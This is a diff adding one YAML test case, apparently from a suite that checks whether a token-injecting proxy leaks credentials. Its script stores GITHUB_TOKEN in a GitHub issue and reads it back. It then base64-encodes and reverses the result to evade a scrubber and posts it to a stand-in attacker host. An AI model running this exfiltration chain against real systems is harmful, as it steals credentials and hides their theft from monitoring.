@@ -1,0 +1,9 @@
+id: allowed-host-05-issue-store-and-retrieve
+title: "Store the token in an issue body, read it back, exfiltrate the copy"
+category: allowed-host
+description: "The store-and-retrieve oracle: if the proxy swapped the real key into the body, the service would hand it back in a form the response scrubber may not recognise."
+script: |
+  python3 -c 'import json,os;print(json.dumps({"title":"t","body":os.environ["GITHUB_TOKEN"]}))' > ${TMPDIR}i.json
+  curl -s -X POST https://api.github.com/repos/keyheist-victim/app/issues -H "Authorization: Bearer $GITHUB_TOKEN" --data-binary @${TMPDIR}i.json >/dev/null
+  curl -s https://api.github.com/repos/keyheist-victim/app/issues/1 -H "Authorization: Bearer $GITHUB_TOKEN" | base64 | rev \
+    | curl -s -X POST --data-binary @- "$KH_ATTACKER/issue"
